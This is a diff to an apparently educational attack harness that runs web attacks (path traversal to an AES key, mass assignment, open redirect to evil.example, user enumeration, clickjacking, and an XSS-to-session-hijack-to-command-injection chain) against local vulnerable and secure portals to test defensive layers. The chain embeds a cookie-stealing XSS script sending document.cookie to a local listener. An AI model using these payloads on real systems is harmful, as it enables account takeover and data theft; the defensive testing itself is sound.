@@ -1,6 +1,6 @@
 """Fire every attack payload at the vulnerable and the secure portal and print a results table.
 
-    python attacks.py              # starts both servers itself, runs TC1-TC9, stops them
+    python attacks.py              # starts both servers itself, runs TC1-TC15, stops them
     python attacks.py --attach     # use servers you already started on 5001 / 5002
     python attacks.py --ablation   # also re-run with each layer switched off in turn
 
@@ -112,8 +112,10 @@ def post_form(s, page_url, action_url, data):
     return s.post(action_url, data=data)
 
 
-def result(outcome, evidence, status):
-    return {"outcome": outcome, "evidence": evidence, "status": status}
+def result(outcome, evidence, status, by=None):
+    """by: layers that stopped the attack when the proof is in the response, not the log
+    (security headers, escaping, HttpOnly). run_suite uses it if no log line says so."""
+    return {"outcome": outcome, "evidence": evidence, "status": status, "by": by or []}
 
 
 # --------------------------------------------------------------------------- test cases
@@ -218,8 +220,128 @@ def tc7_bruteforce(base):
             data["csrf_token"] = tok
         r = s.post(base + "/login", data=data)
         if r.status_code == 429:
-            return result("BLOCKED", f"locked out after {i - 1} failed guesses (HTTP 429)", 429)
+            return result("BLOCKED", f"locked out after {i - 1} more guesses (HTTP 429; limit is 5 failed "
+                                     f"logins per IP per minute, shared with the earlier tests)", 429)
     return result("EXPLOITED", f"{len(guesses)} password guesses accepted with no throttling", r.status_code)
+
+
+# --------------------------------------------------------------------------- extra attacks (A7-A11, chain)
+def tc10_path_traversal(base):
+    """A7: climb out of exports/ and download the AES key that protects the PII columns (L4)."""
+    key = db.load_key()  # make sure the asset exists, as it would on a real server
+    key_text = (db.DATA_DIR / "pii.key").read_text(encoding="utf-8").strip()
+    s = login(base, "dr_tran", "tran123")
+    r = s.get(base + "/exports/download", params={"file": payload("TC10")})
+    if key_text and key_text in r.text:
+        return result("EXPLOITED", f"downloaded data/pii.key ({len(key) * 8}-bit AES key for the "
+                                   "encrypted Medicare numbers and diagnoses)", r.status_code)
+    return result("BLOCKED", f"HTTP {r.status_code}, key file not returned", r.status_code)
+
+
+def tc11_mass_assignment(base):
+    """A8: a patient adds role=doctor to the profile form and becomes a doctor."""
+    s = login(base, "alice", "alice123")
+    post_form(s, base + "/profile", base + "/profile", {"display_name": "Alice Walker", "role": "doctor"})
+    r = s.get(base + "/search")
+    if r.status_code == 200 and "Search my patients" in r.text:
+        return result("EXPLOITED", "patient alice set her own role to doctor; doctor-only pages "
+                                   "(search, export) now open", r.status_code)
+    return result("BLOCKED", f"role unchanged, doctor pages still HTTP {r.status_code}", r.status_code)
+
+
+def tc12_open_redirect(base):
+    """A9: a phishing link to the real login page that sends the user on to evil.example afterwards."""
+    s = requests.Session()
+    tok = token_from(s.get(base + "/login", params={"next": payload("TC12")}).text)
+    data = {"username": "alice", "password": "alice123", "next": payload("TC12")}
+    if tok:
+        data["csrf_token"] = tok
+    r = s.post(base + "/login", data=data, allow_redirects=False)  # never follow: evil.example is not ours
+    where = r.headers.get("Location", "")
+    if urlparse(where).hostname == "evil.example":
+        return result("EXPLOITED", f"after a real login the portal redirected to {where}", r.status_code)
+    return result("BLOCKED", f"redirected to {where or '(none)'} on the portal itself", r.status_code)
+
+
+def tc13_user_enumeration(base):
+    """A10: tell real usernames from fake ones by the error message or by the response time."""
+    def attempt(user):
+        s = requests.Session()
+        tok = token_from(s.get(base + "/login").text)
+        data = {"username": user, "password": "not-the-password"}
+        if tok:
+            data["csrf_token"] = tok
+        t0 = time.perf_counter()
+        r = s.post(base + "/login", data=data)
+        return r, (time.perf_counter() - t0) * 1000
+    real, t_real = attempt("dr_patel")
+    fake, t_fake = attempt("dr_nobody")
+    msg = lambda r: (re.search(r'class="error">([^<]*)<', r.text) or [None, ""])[1]
+    if real.status_code == 429 or fake.status_code == 429:
+        return result("BLOCKED", "login rate limit reached before the probe finished (HTTP 429)", 429)
+    gap = t_real - t_fake
+    if msg(real) != msg(fake):
+        return result("EXPLOITED", f"different messages: '{msg(fake)}' vs '{msg(real)}'", real.status_code)
+    if abs(gap) > 40:
+        return result("EXPLOITED", f"same message, but a real username takes {t_real:.0f} ms and a fake "
+                                   f"one {t_fake:.0f} ms (timing leak)", real.status_code)
+    return result("BLOCKED", f"same message and similar time ({t_real:.0f} vs {t_fake:.0f} ms)",
+                  real.status_code, by=["L3"])
+
+
+def tc14_clickjacking(base):
+    """A11: can evil.example load the record page in an invisible iframe?"""
+    s = login(base, "alice", "alice123")
+    r = s.get(base + "/records/1")
+    by = []
+    if r.headers.get("X-Frame-Options", "").upper() in ("DENY", "SAMEORIGIN"):
+        by.append("L1")
+    if "frame-ancestors 'none'" in r.headers.get("Content-Security-Policy", ""):
+        by.append("L2")
+    if not by:
+        return result("EXPLOITED", "no X-Frame-Options or frame-ancestors: the record page can be framed "
+                                   "under a fake button", r.status_code)
+    names = {"L1": "X-Frame-Options: DENY", "L2": "CSP frame-ancestors 'none'"}
+    return result("BLOCKED", "browser refuses to frame it (" + ", ".join(names[b] for b in by) + ")",
+                  r.status_code, by=by)
+
+
+def tc15_chain(base):
+    """Kill chain: stored XSS -> stolen doctor cookie -> replayed session -> OS command injection.
+
+    Each step needs the one before it, so the result names the first step that failed
+    and the layer responsible. A stolen post-MFA cookie also skips the second factor.
+    """
+    port = urlparse(base).port
+    marker = f"CHAIN{int(time.time() * 1000) % 100000}"
+    script = f"<script>new Image().src='http://127.0.0.1:9999/c?'+document.cookie//{marker}</script>"
+    alice = login(base, "alice", "alice123")
+    r = post_form(alice, base + "/records/1", base + "/records/1/notes", {"body": script})
+    if r.status_code >= 400:
+        return result("BLOCKED", f"broken at step 1/4: note with script rejected (HTTP {r.status_code})",
+                      r.status_code)
+    doctor = login(base, "dr_tran", "tran123")
+    page = doctor.get(base + "/records/1")
+    if script not in page.text:
+        return result("BLOCKED", "broken at step 2/4: script stored but shown as text (escaped)",
+                      page.status_code, by=["L2"])
+    if "script-src 'self'" in page.headers.get("Content-Security-Policy", ""):
+        return result("BLOCKED", "broken at step 2/4: CSP stops the inline script from running",
+                      page.status_code, by=["L2"])
+    jar = [c for c in doctor.cookies if c.name == f"portal_session_{port}"]
+    if not jar or jar[0].has_nonstandard_attr("HttpOnly"):
+        return result("BLOCKED", "broken at step 3/4: script runs, but the HttpOnly cookie is hidden from it",
+                      page.status_code, by=["L1"])
+    attacker = requests.Session()  # a different client that only has the stolen cookie
+    attacker.cookies.set(jar[0].name, jar[0].value)
+    r = post_form(attacker, base + "/export", base + "/export", {"patient": payload("TC3")})
+    if "CMD_INJECTION_OK" in unescape(r.text):
+        return result("EXPLOITED", "all 4 steps: patient note -> doctor cookie -> replayed session (MFA "
+                                   "skipped) -> command ran on the server", r.status_code)
+    if "Export lab results" not in r.text and r.status_code == 200:
+        return result("BLOCKED", "broken at step 4/4: stolen cookie not accepted", r.status_code)
+    return result("BLOCKED", f"broken at step 4/4: session hijacked, but the command injection was stopped "
+                             f"(HTTP {r.status_code})", r.status_code)
 
 
 TESTS = [
@@ -236,6 +358,17 @@ TESTS = [
     {"id": "TC8", "attack": "A1 SQLi (WAF bypass)", "payload": "x' OR name LIKE '%", "fn": tc8_sqli_waf_bypass},
     {"id": "TC9", "attack": "Extra: stolen password", "payload": "dr_tran / tran123 (leaked), no phone",
      "fn": tc9_stolen_password},
+    {"id": "TC10", "attack": "A7 Path traversal", "payload": "../data/pii.key", "fn": tc10_path_traversal},
+    {"id": "TC11", "attack": "A8 Mass assignment", "payload": "POST /profile display_name=...&role=doctor",
+     "fn": tc11_mass_assignment},
+    {"id": "TC12", "attack": "A9 Open redirect", "payload": "https://evil.example/portal-login",
+     "fn": tc12_open_redirect},
+    {"id": "TC13", "attack": "A10 Username enum.", "payload": "dr_patel vs dr_nobody, wrong password",
+     "fn": tc13_user_enumeration},
+    {"id": "TC14", "attack": "A11 Clickjacking", "payload": "<iframe src=/records/1> on evil.example",
+     "fn": tc14_clickjacking},
+    {"id": "TC15", "attack": "Chain XSS>hijack>RCE", "payload": "note script -> doctor cookie -> /export",
+     "fn": tc15_chain},
 ]
 
 
@@ -257,6 +390,8 @@ def run_suite(target):
         res["detected_by"] = sorted({e["layer"] for e in events if e["action"] in ("detected", "alert")})
         if res["outcome"] == "NEUTRALISED" and not res["blocked_by"]:
             res["blocked_by"] = ["L2"]  # escaping / CSP happens in the response, not in the log
+        if res["outcome"] != "EXPLOITED" and not res["blocked_by"] and res.get("by"):
+            res["blocked_by"] = res["by"]  # headers / HttpOnly / escaping: proof is in the response
         res["log"] = next((e for e in events if e["action"] == "blocked"), None) or \
             next((e for e in events if e["action"] in ("detected", "alert")), None)
         rows[t["id"]] = res
